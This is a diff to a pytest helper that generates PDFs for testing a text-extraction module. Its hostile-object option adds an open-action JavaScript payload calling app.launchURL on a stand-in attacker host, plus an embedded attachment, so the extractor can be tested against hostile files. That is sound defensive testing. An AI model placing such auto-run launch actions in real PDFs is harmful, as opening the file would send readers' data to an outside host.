@@ -2,6 +2,7 @@ from io import BytesIO
 
 import pytest
 from pypdf import PdfWriter
+from pypdf.actions import JavaScript
 from pypdf.generic import DecodedStreamObject, DictionaryObject, NameObject
 
 from src.extraction import MAX_HTML_DEPTH, ExtractionFailed, extract_html, extract_pdf
@@ -12,6 +13,7 @@ def _pdf(
     title: str | None = None,
     hostile_objects: bool = False,
     compressed: bool = False,
+    inline_image: bool = False,
 ) -> bytes:
     writer = PdfWriter()
     font = DictionaryObject(
@@ -30,14 +32,17 @@ def _pdf(
         if text:
             escaped = text.replace("\\", "\\\\").replace("(", "\\(").replace(")", "\\)")
             stream = DecodedStreamObject()
-            stream.set_data(f"BT /F1 12 Tf 72 720 Td ({escaped}) Tj ET".encode())
+            content = f"BT /F1 12 Tf 72 720 Td ({escaped}) Tj ET".encode()
+            if inline_image:
+                content += b" q BI /W 1 /H 1 /CS /G /BPC 8 ID \x00 EI Q"
+            stream.set_data(content)
             if compressed:
                 stream = stream.flate_encode()
             page[NameObject("/Contents")] = writer._add_object(stream)  # noqa: SLF001
     if title is not None:
         writer.add_metadata({"/Title": title})
     if hostile_objects:
-        writer.add_js("app.launchURL('https://attacker.invalid/secret')")
+        writer.add_open_action(JavaScript("app.launchURL('https://attacker.invalid/secret')"))
         writer.add_attachment("private.txt", b"embedded private material")
     output = BytesIO()
     writer.write(output)
